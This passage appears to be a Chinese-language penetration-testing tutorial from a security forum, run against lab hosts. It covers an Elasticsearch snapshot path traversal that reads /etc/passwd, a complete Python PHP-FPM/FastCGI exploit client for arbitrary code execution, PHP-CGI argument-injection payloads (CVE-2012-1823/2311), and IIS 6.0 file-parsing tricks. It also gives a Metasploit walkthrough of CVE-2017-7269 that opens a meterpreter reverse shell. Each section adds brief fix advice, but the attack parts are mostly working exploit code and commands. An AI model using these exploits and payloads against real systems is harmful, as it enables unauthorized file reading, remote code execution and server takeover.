+<pre><code class="language-javascript">PUT /_snapshot/test HTTP/1.1
+Host: 10.10.10.131:9200
+User-Agent: Mozilla/5.0 (Windows NT 6.3; Win64; x64; rv:61.0) Gecko/20100101 Firefox/61.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+Accept-Encoding: gzip, deflate
+Connection: close
+Upgrade-Insecure-Requests: 1
+Cache-Control: max-age=0
+Content-Length: 110
+
+{
+    "type": "fs",
+    "settings": {
+        "location": "/usr/share/elasticsearch/repo/test" 
+    }
+}</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204225438c7b463ddc28a51.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204225438c7b463ddc28a51.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>创建一个快照：</p>
+<pre><code class="language-javascript">PUT /_snapshot/tes2t HTTP/1.1
+Host: 10.10.10.131:9200
+User-Agent: Mozilla/5.0 (Windows NT 6.3; Win64; x64; rv:61.0) Gecko/20100101 Firefox/61.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+Accept-Encoding: gzip, deflate
+Connection: close
+Upgrade-Insecure-Requests: 1
+Cache-Control: max-age=0
+Content-Length: 128
+
+{
+    "type": "fs",
+    "settings": {
+        "location": "/usr/share/elasticsearch/repo/test/snapshot-backdata" 
+    }
+}</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042253b5c76391088861e5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042253b5c76391088861e5.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>访问地址：IP:9200/_snapshot/test/backdata%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042253263cf6e52b869ff2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042253263cf6e52b869ff2.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>观察返回结果为ASCII编码：</p>
+<p>可以用工具进行转换，或者直接使用Chrome-右键-检查-Console:</p>
+<p>输入String.fromCharCode(ASCII码)，执行结果如下：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042253f985163711cea99a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042253f985163711cea99a.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>Fastcgi未授权访问及任意命令执行</strong></p>
+<p>Fastcgi</p>
+<p>Fastcgi是一个通信协议，只不过它是存在于服务器中间件和某个语言的后端之间进行数据交换的协议。Fastcgi协议是由多个recode组成，recode也有header和body，服务器中间件将接收到的数据按照Fastcgi协议以header、body的形式封装后发到语言后端，语言后端拿到数据，进行指定的操作，并且将结果按照该协议封装好发送给服务器中间件。</p>
+<p>原理</p>
+<p>由于服务器使用了Fastcgi协议并且将9000端口对外网开放了，那么就可以利用该协议未授权访问了。</p>
+<p>环境搭建</p>
+<p>利用vulhub搭建</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422522cb82f6b101872f4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422522cb82f6b101872f4.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>payload</p>
+<pre><code class="language-javascript">import socket
+import random
+import argparse
+import sys
+from io import BytesIO
+
+# Referrer: [url]https://github.com/wuyunfeng/Python-FastCGI-Client[/url]
+
+PY2 = True if sys.version_info.major == 2 else False
+
+
+def bchr(i):
+    if PY2:
+        return force_bytes(chr(i))
+    else:
+        return bytes(&lt;i&gt;)
+
+def bord(c):
+    if isinstance(c, int):
+        return c
+    else:
+        return ord(c)
+
+def force_bytes(s):
+    if isinstance(s, bytes):
+        return s
+    else:
+        return s.encode('utf-8', 'strict')
+
+def force_text(s):
+    if issubclass(type(s), str):
+        return s
+    if isinstance(s, bytes):
+        s = str(s, 'utf-8', 'strict')
+    else:
+        s = str(s)
+    return s
+
+
+class FastCGIClient:
+    """A Fast-CGI Client for Python"""
+
+    # private
+    __FCGI_VERSION = 1
+
+    __FCGI_ROLE_RESPONDER = 1
+    __FCGI_ROLE_AUTHORIZER = 2
+    __FCGI_ROLE_FILTER = 3
+
+    __FCGI_TYPE_BEGIN = 1
+    __FCGI_TYPE_ABORT = 2
+    __FCGI_TYPE_END = 3
+    __FCGI_TYPE_PARAMS = 4
+    __FCGI_TYPE_STDIN = 5
+    __FCGI_TYPE_STDOUT = 6
+    __FCGI_TYPE_STDERR = 7
+    __FCGI_TYPE_DATA = 8
+    __FCGI_TYPE_GETVALUES = 9
+    __FCGI_TYPE_GETVALUES_RESULT = 10
+    __FCGI_TYPE_UNKOWNTYPE = 11
+
+    __FCGI_HEADER_SIZE = 8
+
+    # request state
+    FCGI_STATE_SEND = 1
+    FCGI_STATE_ERROR = 2
+    FCGI_STATE_SUCCESS = 3
+
+    def __init__(self, host, port, timeout, keepalive):
+        self.host = host
+        self.port = port
+        self.timeout = timeout
+        if keepalive:
+            self.keepalive = 1
+        else:
+            self.keepalive = 0
+        self.sock = None
+        self.requests = dict()
+
+    def __connect(self):
+        self.sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        self.sock.settimeout(self.timeout)
+        self.sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+        # if self.keepalive:
+        #     self.sock.setsockopt(socket.SOL_SOCKET, socket.SOL_KEEPALIVE, 1)
+        # else:
+        #     self.sock.setsockopt(socket.SOL_SOCKET, socket.SOL_KEEPALIVE, 0)
+        try:
+            self.sock.connect((self.host, int(self.port)))
+        except socket.error as msg:
+            self.sock.close()
+            self.sock = None
+            print(repr(msg))
+            return False
+        return True
+
+    def __encodeFastCGIRecord(self, fcgi_type, content, requestid):
+        length = len(content)
+        buf = bchr(FastCGIClient.__FCGI_VERSION) \
+               + bchr(fcgi_type) \
+               + bchr((requestid &gt;&gt; 8) &amp; 0xFF) \
+               + bchr(requestid &amp; 0xFF) \
+               + bchr((length &gt;&gt; 8) &amp; 0xFF) \
+               + bchr(length &amp; 0xFF) \
+               + bchr(0) \
+               + bchr(0) \
+               + content
+        return buf
+
+    def __encodeNameValueParams(self, name, value):
+        nLen = len(name)
+        vLen = len(value)
+        record = b''
+        if nLen &lt; 128:
+            record += bchr(nLen)
+        else:
+            record += bchr((nLen &gt;&gt; 24) | 0x80) \
+                      + bchr((nLen &gt;&gt; 16) &amp; 0xFF) \
+                      + bchr((nLen &gt;&gt; 8) &amp; 0xFF) \
+                      + bchr(nLen &amp; 0xFF)
+        if vLen &lt; 128:
+            record += bchr(vLen)
+        else:
+            record += bchr((vLen &gt;&gt; 24) | 0x80) \
+                      + bchr((vLen &gt;&gt; 16) &amp; 0xFF) \
+                      + bchr((vLen &gt;&gt; 8) &amp; 0xFF) \
+                      + bchr(vLen &amp; 0xFF)
+        return record + name + value
+
+    def __decodeFastCGIHeader(self, stream):
+        header = dict()
+        header['version'] = bord(stream[0])
+        header['type'] = bord(stream[1])
+        header['requestId'] = (bord(stream[2]) &lt;&lt; 8) + bord(stream[3])
+        header['contentLength'] = (bord(stream[4]) &lt;&lt; 8) + bord(stream[5])
+        header['paddingLength'] = bord(stream[6])
+        header['reserved'] = bord(stream[7])
+        return header
+
+    def __decodeFastCGIRecord(self, buffer):
+        header = buffer.read(int(self.__FCGI_HEADER_SIZE))
+
+        if not header:
+            return False
+        else:
+            record = self.__decodeFastCGIHeader(header)
+            record['content'] = b''
+
+            if 'contentLength' in record.keys():
+                contentLength = int(record['contentLength'])
+                record['content'] += buffer.read(contentLength)
+            if 'paddingLength' in record.keys():
+                skiped = buffer.read(int(record['paddingLength']))
+            return record
+
+    def request(self, nameValuePairs={}, post=''):
+        if not self.__connect():
+            print('connect failure! please check your fasctcgi-server !!')
+            return
+
+        requestId = random.randint(1, (1 &lt;&lt; 16) - 1)
+        self.requests[requestId] = dict()
+        request = b""
+        beginFCGIRecordContent = bchr(0) \
+                                 + bchr(FastCGIClient.__FCGI_ROLE_RESPONDER) \
+                                 + bchr(self.keepalive) \
+                                 + bchr(0) * 5
+        request += self.__encodeFastCGIRecord(FastCGIClient.__FCGI_TYPE_BEGIN,
+                                              beginFCGIRecordContent, requestId)
+        paramsRecord = b''
+        if nameValuePairs:
+            for (name, value) in nameValuePairs.items():
+                name = force_bytes(name)
+                value = force_bytes(value)
+                paramsRecord += self.__encodeNameValueParams(name, value)
+
+        if paramsRecord:
+            request += self.__encodeFastCGIRecord(FastCGIClient.__FCGI_TYPE_PARAMS, paramsRecord, requestId)
+        request += self.__encodeFastCGIRecord(FastCGIClient.__FCGI_TYPE_PARAMS, b'', requestId)
+
+        if post:
+            request += self.__encodeFastCGIRecord(FastCGIClient.__FCGI_TYPE_STDIN, force_bytes(post), requestId)
+        request += self.__encodeFastCGIRecord(FastCGIClient.__FCGI_TYPE_STDIN, b'', requestId)
+
+        self.sock.send(request)
+        self.requests[requestId]['state'] = FastCGIClient.FCGI_STATE_SEND
+        self.requests[requestId]['response'] = b''
+        return self.__waitForResponse(requestId)
+
+    def __waitForResponse(self, requestId):
+        data = b''
+        while True:
+            buf = self.sock.recv(512)
+            if not len(buf):
+                break
+            data += buf
+
+        data = BytesIO(data)
+        while True:
+            response = self.__decodeFastCGIRecord(data)
+            if not response:
+                break
+            if response['type'] == FastCGIClient.__FCGI_TYPE_STDOUT \
+                    or response['type'] == FastCGIClient.__FCGI_TYPE_STDERR:
+                if response['type'] == FastCGIClient.__FCGI_TYPE_STDERR:
+                    self.requests['state'] = FastCGIClient.FCGI_STATE_ERROR
+                if requestId == int(response['requestId']):
+                    self.requests[requestId]['response'] += response['content']
+            if response['type'] == FastCGIClient.FCGI_STATE_SUCCESS:
+                self.requests[requestId]
+        return self.requests[requestId]['response']
+
+    def __repr__(self):
+        return "fastcgi connect host:{} port:{}".format(self.host, self.port)
+
+
+if __name__ == '__main__':
+    parser = argparse.ArgumentParser(description='Php-fpm code execution vulnerability client.')
+    parser.add_argument('host', help='Target host, such as 127.0.0.1')
+    parser.add_argument('file', help='A php file absolute path, such as /usr/local/lib/php/System.php')
+    parser.add_argument('-c', '--code', help='What php code your want to execute', default='&lt;?php phpinfo(); exit; ?&gt;')
+    parser.add_argument('-p', '--port', help='FastCGI port', default=9000, type=int)
+
+    args = parser.parse_args()
+
+    client = FastCGIClient(args.host, args.port, 3, 0)
+    params = dict()
+    documentRoot = "/"
+    uri = args.file
+    content = args.code
+    params = {
+        'GATEWAY_INTERFACE': 'FastCGI/1.0',
+        'REQUEST_METHOD': 'POST',
+        'SCRIPT_FILENAME': documentRoot + uri.lstrip('/'),
+        'SCRIPT_NAME': uri,
+        'QUERY_STRING': '',
+        'REQUEST_URI': uri,
+        'DOCUMENT_ROOT': documentRoot,
+        'SERVER_SOFTWARE': 'php/fcgiclient',
+        'REMOTE_ADDR': '127.0.0.1',
+        'REMOTE_PORT': '9985',
+        'SERVER_ADDR': '127.0.0.1',
+        'SERVER_PORT': '80',
+        'SERVER_NAME': "localhost",
+        'SERVER_PROTOCOL': 'HTTP/1.1',
+        'CONTENT_TYPE': 'application/text',
+        'CONTENT_LENGTH': "%d" % len(content),
+        'PHP_VALUE': 'auto_prepend_file = php://input',
+        'PHP_ADMIN_VALUE': 'allow_url_include = On'
+    }
+    response = client.request(params, content)
+    print(force_text(response))
+</code></pre>
+<p>利用方法</p>
+<p>使用命令访问一个非.php的文件</p>
+<pre><code class="language-javascript">python fpm.py 10.10.10.131 /etc/passwd</code></pre>
+<p>无法访问，访问被拒绝</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422498c5e67cb65ac3673.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422498c5e67cb65ac3673.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>使用命令执行一个默认存在的php文件</p>
+<pre><code class="language-javascript">python fpm.py 10.10.10.131 /usr/local/lib/php/PEAR.php</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204225061306140c2f00c5a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204225061306140c2f00c5a.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>访问成功，由此可见，只能对.php文件进行非授权访问。</p>
+<p>还可以任意命令执行</p>
+<pre><code class="language-javascript">python fpm.py 10.10.10.131 /usr/local/lib/php/PEAR.php -c '&lt;?php echo `pwd`; ?&gt;' </code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422508a90098d3b62fba9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422508a90098d3b62fba9.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>修复方法</p>
+<p>​   禁止9000端口对外开放</p>
+<p><strong>PHPCGI</strong></p>
+<p>PHPCGI远程代码执行</p>
+<p>CGI和FastCGI的区别</p>
+<p>CGI：用户每发送一个请求，CGI都会创建一个子进程执行请求，将执行结果返回给用户，然后结束子进程。不能同时接受大量请求；</p>
+<p>FastCGI：将进程一直在后台运行，接收数据包，执行后返回结果，自身不退出。</p>
+<p>漏洞成因</p>
+<p>if(!cgi) getopt(...) 被删掉了。</p>
+<p>if(!cgi) getopt(...) 限制Web请求中不允许传入参数。</p>
+<p>CVE代号</p>
+<p>CVE-2012-1823</p>
+<p>CVE-2012-2311</p>
+<p>当CVE-2012-1823爆出来后官方进行了修补，但是新的版本5.4.2和5.3.12，但是修复不完全，可以使用空白符加-的方式进行绕过，衍生出CVE-2012-2311</p>
+<p>环境搭建</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042305f5b9343175123772.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042305f5b9343175123772.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422555d824ad9e688204e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422555d824ad9e688204e.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>访问 [url]<a href="https://www.t00ls.com/" target="_blank">http://10.10.10.131:8080/</a>[/url]</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204225409a9ca83c18b059f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204225409a9ca83c18b059f.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>利用方法</p>
+<p>最简单方式 -s 显示页面源码</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042250c8744e4d3cf0add6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042250c8744e4d3cf0add6.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>利用-d指定auto_prepend_file来制造任意文件包含漏洞</p>
+<pre><code class="language-javascript">-d+allow_url_include%3don+-d+auto_prepend_file%3dphp%3a//input
+&lt;?php echo shell_exec("ls");?&gt;</code></pre>
+<p>开启文件包含并且可以POST传参</p>
+<p>抓包</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120423056d36e7049b6a5eb8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120423056d36e7049b6a5eb8.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>修改为POST传参方式，修改请求头请求体，代码执行成功</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042257c1648aa1c7c33323.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042257c1648aa1c7c33323.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>修复方法</p>
+<p>先跳过所有的空白字符，再判断第一个字符是不是 -</p>
+<p>备注</p>
+<p>-c 指定php.ini文件的位置</p>
+<p>-n 不要加载php.ini文件 </p>
+<p>-d 指定配置项</p>
+<p>-b 启动fastcgi进程 </p>
+<p>-s 显示文件源码 </p>
+<p>-T 执行指定次该文件</p>
+<p>-h和-? 显示帮助</p>
+<p><strong>IIS</strong></p>
+<p>IIS6.0文件解析漏洞</p>
+<p>漏洞介绍</p>
+<p>IIS 6.0在处理含有特殊符号的文件路径时会出现逻辑错误，从而造成文件解析漏洞。</p>
+<p>两种不同的利用方式：</p>
+<p>/test.asp/test.jpg</p>
+<p>test.asp;.jpg</p>
+<p>漏洞影响版本</p>
+<p>IIS 6.0</p>
+<p>原理</p>
+<p>当WEB目录下，文件名以 xxx.asp;xxx.xxx 来进行命名的时候，此文件将送交asp.dll解析(也就是执行脚本)</p>
+<p>当WEB目录下，在访问以 xxx.asp 命名的目录下的任意文件时，此文件将送交asp.dll解析(也就是执行脚本)</p>
+<p>IIS6.0核心处理代码</p>
+<pre><code class="language-javascript">//reverse code by golds7n with ida
+int __thiscall Url(void *this, char *UrlStruct)
+{
+  void *pW3_URL_INFO; // esi@1
+  int bSuccess; // eax@1
+  const wchar_t *i; // eax@2
+  wchar_t *wcsSlashTemp; // ebx@6
+  int wcsTemp; // eax@6
+  int wcs_Exten; // eax@6
+  int v8; // esi@9
+  int v10; // eax@11
+  int v11; // ST04_4@13
+  int v12; // eax@13
+  int ExtenDll; // eax@19
+  int Extenisa; // eax@20
+  int ExtenExe; // eax@21
+  int ExtenCgi; // eax@22
+  int ExtenCom; // eax@23
+  int ExtenMap; // eax@24
+  int Entry; // [sp+Ch] [bp-148h]@6
+  wchar_t *wcsMaohaoTemp; // [sp+10h] [bp-144h]@6
+  unsigned int dotCount; // [sp+14h] [bp-140h]@1
+  wchar_t *Str; // [sp+18h] [bp-13Ch]@3
+  char *url_FileName; // [sp+1Ch] [bp-138h]@1
+  char Url_FileExtenName; // [sp+20h] [bp-134h]@1
+  char v25; // [sp+50h] [bp-104h]@1
+
+ dotCount = 0;
+  pW3_URL_INFO = this;
+  STRU::STRU(&amp;Url_FileExtenName, &amp;v25, 0x100u);
+  url_FileName = (char *)pW3_URL_INFO + 228;
+  bSuccess = STRU::Copy((char *)pW3_URL_INFO + 228, UrlStruct);
+  if ( bSuccess &lt; 0 )
+    goto SubEnd;
+  for ( i = (const wchar_t *)STRU::QueryStr((char *)pW3_URL_INFO + 228); ; i = Str + 1 )
+  {
+    Str = _wcschr(i, '.');   ***********N1************
+    if ( !Str )
+      break;
+    ++dotCount;
+    if ( dotCount &gt; W3_URL_INFO::sm_cMaxDots )
+      break;
+    bSuccess = STRU::Copy(&amp;Url_FileExtenName, Str);
+    if ( bSuccess &lt; 0 )
+      goto SubEnd;
+    wcsSlashTemp = _wcschr(Str, '/'); ***********N2************
+    JUMPOUT(wcsSlashTemp, 0, loc_5A63FD37);
+    wcsTemp = STRU::QueryStr(&amp;Url_FileExtenName);
+    wcsMaohaoTemp = _wcschr((const wchar_t *)wcsTemp, ':');  ***********N3************
+    JUMPOUT(wcsMaohaoTemp, 0, loc_5A63FD51);
+    wcs_Exten = STRU::QueryStr(&amp;Url_FileExtenName);
+    __wcslwr((wchar_t *)wcs_Exten);
+    if ( META_SCRIPT_MAP::FindEntry(&amp;Url_FileExtenName, &amp;Entry) )
+    {
+      *((_DWORD *)pW3_URL_INFO + 201) = Entry;
+      JUMPOUT(wcsSlashTemp, 0, loc_5A63FDAD);
+      STRU::Reset((char *)pW3_URL_INFO + 404);
+      break;
+    }
+    if ( STRU::QueryCCH(&amp;Url_FileExtenName) == 4 )
+    {
+      ExtenDll = STRU::QueryStr(&amp;Url_FileExtenName);
+      if ( !_wcscmp(L".dll", (const wchar_t *)ExtenDll)
+        || (Extenisa = STRU::QueryStr(&amp;Url_FileExtenName), !_wcscmp(L".isa", (const wchar_t *)Extenisa)) )
+        JUMPOUT(loc_5A63FD89);
+      ExtenExe = STRU::QueryStr(&amp;Url_FileExtenName);
+      if ( !_wcscmp(L".exe", (const wchar_t *)ExtenExe)
+        || (ExtenCgi = STRU::QueryStr(&amp;Url_FileExtenName), !_wcscmp(L".cgi", (const wchar_t *)ExtenCgi))
+        || (ExtenCom = STRU::QueryStr(&amp;Url_FileExtenName), !_wcscmp(L".com", (const wchar_t *)ExtenCom)) )
+        JUMPOUT(loc_5A63FD89);
+      ExtenMap = STRU::QueryStr(&amp;Url_FileExtenName);
+      JUMPOUT(_wcscmp(L".map", (const wchar_t *)ExtenMap), 0, loc_5A63FD7B);
+    }
+  }
+  if ( *((_DWORD *)pW3_URL_INFO + 201)
+    || (v10 = *((_DWORD *)pW3_URL_INFO + 202), v10 == 3)
+    || v10 == 2
+    || (v11 = *(_DWORD *)(*((_DWORD *)pW3_URL_INFO + 204) + 0xC4C),
+        v12 = STRU::QueryStr(url_FileName),
+        bSuccess = SelectMimeMappingForFileExt(v12, v11, (char *)pW3_URL_INFO + 756, (char *)pW3_URL_INFO + 1012),
+        bSuccess &gt;= 0) )
+    v8 = 0;
+  else
+SubEnd:
+    v8 = bSuccess;
+  STRU::_STRU(&amp;Url_FileExtenName);
+  return v8;
+}</code></pre>
+<p>上述代码中，作星号标记的是N1,N2,N3，分别检测点号,反斜杠和分号。</p>
+<p>大概流程为:</p>
+<p>请求 /aaa.asp;xxxx.jpg</p>
+<p>N1:从头部查找查找 "."号,获得 .asp;xxxx.jpg</p>
+<p>N2:查找";"号,如果有则内存截断</p>
+<p>N3:查找"/",如果有则内存截断</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042253659076536d338949.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042253659076536d338949.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>最终,将保留下来 .asp 字符串,从META_SCRIPT_MAP脚本映射表里与扩展名匹配对比,并反馈给了asp.dll处理</p>
+<p>利用方法</p>
+<p>新建一个名为“test.asp”的目录，该目录中的任何文件都被IIS当做asp程序执行（特殊符号是“/”）；</p>
+<p>访问[img]<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.t00ls.com" target="_blank">http://10.10.10.136/test.asp/1.jpg</a>[/img] 1.jpg文件被当做.asp文件解析。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422482751ab61ffd0f94e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422482751ab61ffd0f94e.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>上传名为“test.asp;.jpg”的文件，虽然该文件真正的后缀名是“.jpg”，但由于含有特殊符号“;”，仍会被IIS当做asp程序执行。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042314ebdd5464fab90739.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042314ebdd5464fab90739.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>假设我们上传的文件为test.asp;.jpg，访问[url]<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.t00ls.com" target="_blank">http://10.10.10.136/test.asp</a>[/url];.jpg，文件被解析。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422485865acb2aa2da6c1.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422485865acb2aa2da6c1.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>修复方法
+​   升级版本！</p>
+<p>IIS命令执行漏洞</p>
+<p>编号 CVE-2017-7269</p>
+<p>CVE-2017-7269是IIS 6.0中存在的一个栈溢出漏洞，在IIS6.0处理PROPFIND指令的时候，由于对url的长度没有进行有效的长度控制和检查，导致执行memcpy对虚拟路径进行构造的时候，引发栈溢出，该漏洞可以导致远程代码执行。</p>
+<p>环境及版本</p>
+<p>Windows server 2003 r2</p>
+<p>IIS 6.0</p>
+<p>原理</p>
+<p>CVE-2017-7269是IIS 6.0中存在的一个栈溢出漏洞，在IIS6.0处理PROPFIND指令的时候，由于对url的长度没有进行有效的长度控制和检查，导致执行memcpy对虚拟路径进行构造的时候，引发栈溢出，该漏洞可以导致远程代码执行。</p>
+<p>危害</p>
+<p>Getshell，数据</p>
+<p>利用方法</p>
+<p>启动win server2003环境，开启IIS服务及WebDAV服务</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120423075fe5f2d8d5a25dcc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120423075fe5f2d8d5a25dcc.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>下载exp [url]<a href="https://github.com/edwardz246003/IIS_exploit" target="_blank">https://github.com/edwardz246003/IIS_exploit</a>[/url]，使用python执行exploit.py。</p>
+<p>下载exp [url]<a href="https://github.com/zcgonvh/cve-2017-7269" target="_blank">https://github.com/zcgonvh/cve-2017-7269</a>[/url]，把exp复制到kali的/usr/share/metasploit-framework/modules/exploits/windows/iis目录下，测试kali与iis环境联通性。</p>
+<p>启动metasploit ：msfconsole</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042248ddabc469cc9216d0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042248ddabc469cc9216d0.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>查找漏洞编号：search 7269</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042248f50e2f068dbf269a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042248f50e2f068dbf269a.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>进入漏洞模块：use exploit/windows/iis/cve-2017-7269</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422471a6979227992f352.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422471a6979227992f352.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>使用命令show options查看需要填写哪些参数</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042247edf06559688ff497.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042247edf06559688ff497.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>设置靶机IP：set rhost 10.10.10.136</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204224777f582c9987e02ea.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204224777f582c9987e02ea.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>设置靶机web站点：set httphost 10.10.10.136</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204224700a2e0897dacc4f7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204224700a2e0897dacc4f7.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>设置返回载荷：set payload windows/meterpreter/reverse_tcp，返回监听端口默认为4444，未与其他端口冲突，所以不用设置。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042246bcd4e2843a2f7724.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042246bcd4e2843a2f7724.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>设置攻击IP：set lhost 10.10.10.128</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042246d71ceee00ea9a709.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042246d71ceee00ea9a709.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>开始利用漏洞：exploit/run</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042246084801a28ec5e8e9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042246084801a28ec5e8e9.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>返回信息无报错，输入shell发现获得了靶机的shell。登录靶机查看到进程中多了calc.exe的进程，并且用户名为NETWORK SERVICE。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204224641ee4e3dcc5da836.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204224641ee4e3dcc5da836.png" class="size-full visible animated" width="400px"></a></div><p></p>
+<p>修复方法
+​   升级IIS。</p>
+<p>IIS短文件名</p>
+<p>短文件名</p>
+<p>为了兼容16位MS-DOS程序，Windows为文件名较长的文件（和文件夹）生成了对应的windows 8.3 短文件名。</p>
+<p>文件名字符长度超过九位；</p>
+<p>只有前六位字符显示，后续字符用~1代替，若有多个文件前六位相同的同类型文件，则~1递增；</p>
+<p>后缀名最多有三位，多余的被截断。</p>
+<p>在Windows下查看对应的短文件名，可以使用命令 dir /x</p>
